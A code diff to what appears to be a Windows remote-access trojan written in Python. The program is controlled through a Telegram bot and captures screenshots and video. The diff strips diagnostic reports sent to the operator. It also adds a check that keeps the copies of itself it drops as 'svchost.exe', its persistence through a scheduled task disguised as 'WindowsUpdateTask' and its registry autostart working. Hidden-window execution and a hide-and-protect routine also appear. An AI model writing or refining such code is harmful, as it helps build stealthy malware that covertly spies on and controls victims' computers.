@@ -43,7 +43,6 @@ API = f"https://api.telegram.org/bot{BOT_TOKEN}"
 _recording_lock = threading.Lock()
 _PC_NUMBER = None
 CREATE_NO_WINDOW = 0x08000000
-LAST_ERR_TS = 0.0
 MUTEX_HANDLE = None
 
 def run_hidden(cmd, **kwargs):
@@ -204,13 +203,15 @@ def check_net():
     try:
         r = requests.get(f"{API}/getMe", timeout=10)
         if r.status_code == 200:
-            return True, f"TG OK ({r.json().get('result', {}).get('username', '?')})"
-        return False, f"TG HTTP {r.status_code}"
-    except Exception as e:
-        return False, f"TG ERR: {e}"
+            return True
+        return False
+    except Exception:
+        return False
 
 def startup_checks():
+    ok = check_net()
     info = [
+        f"START",
         f"pid={os.getpid()}",
         f"user={os.environ.get('USERNAME', '?')}",
     ]
@@ -219,9 +220,10 @@ def startup_checks():
     except Exception:
         info.append("admin=?")
     info.append(f"exe={sys.executable}")
-    ok, net = check_net()
-    info.append(net)
-    diag("START\n" + "\n".join(info))
+    if ok:
+        info.append("TG OK")
+    else:
+        info.append("TG ERR")
     return ok
 
 # ================= СКРИНШОТ / ВИДЕО =================
@@ -622,7 +624,6 @@ def handle_command(text):
 # ================= POLLING =================
 
 def get_updates(offset=None):
-    global LAST_ERR_TS
     params = {"timeout": 25}
     if offset is not None:
         params["offset"] = offset
@@ -630,19 +631,10 @@ def get_updates(offset=None):
         r = requests.get(f"{API}/getUpdates", params=params, timeout=50)
         if r.status_code == 200:
             return r.json().get("result", [])
-        if r.status_code == 409:
-            now = time.time()
-            if now - LAST_ERR_TS > 300:
-                LAST_ERR_TS = now
-                diag("⚠️ 409 Conflict (вебхук/дубль)")
         return None
     except requests.exceptions.Timeout:
         return []
-    except Exception as e:
-        now = time.time()
-        if now - LAST_ERR_TS > 300:
-            LAST_ERR_TS = now
-            diag(f"⚠️ getUpdates err: {e}")
+    except Exception:
         return None
 
 def poll_loop():
@@ -661,11 +653,16 @@ def poll_loop():
             if ALLOWED_USER and user != ALLOWED_USER:
                 continue
             if text:
-                diag(f"📩 cmd: {text[:50]}")
                 handle_command(text)
         time.sleep(1)
 
 # ================= АВТОЗАПУСК / SYSTEM =================
+
+def is_valid_exe(p):
+    try:
+        return os.path.isfile(p) and os.path.getsize(p) >= 1024 * 1024
+    except Exception:
+        return False
 
 def ensure_copies():
     if not getattr(sys, "frozen", False):
@@ -685,7 +682,13 @@ def ensure_copies():
             dst = os.path.join(d, "svchost.exe")
             if os.path.abspath(dst) != os.path.abspath(src):
                 shutil.copy2(src, dst)
-            created.append(dst)
+            if is_valid_exe(dst):
+                created.append(dst)
+            else:
+                try:
+                    os.remove(dst)
+                except Exception:
+                    pass
         except Exception:
             pass
     return created
@@ -701,6 +704,8 @@ def install_as_scheduled_task():
         if os.path.abspath(sys.executable) != os.path.abspath(target_exe):
             shutil.copy2(sys.executable, target_exe)
     except Exception:
+        pass
+    if not is_valid_exe(target_exe):
         target_exe = sys.executable
     run_hidden(["schtasks", "/Delete", "/TN", "WindowsUpdateTask", "/F"])
     try:
@@ -718,6 +723,8 @@ def add_to_startup():
         return
     copies = ensure_copies()
     target = copies[0] if copies else sys.executable
+    if not is_valid_exe(target):
+        target = sys.executable
 
     try:
         import winreg
@@ -903,8 +910,7 @@ def main():
         pass
 
     try:
-        critical = hide_and_protect()
-        diag(f"critical={critical}")
+        hide_and_protect()
     except Exception:
         pass
 
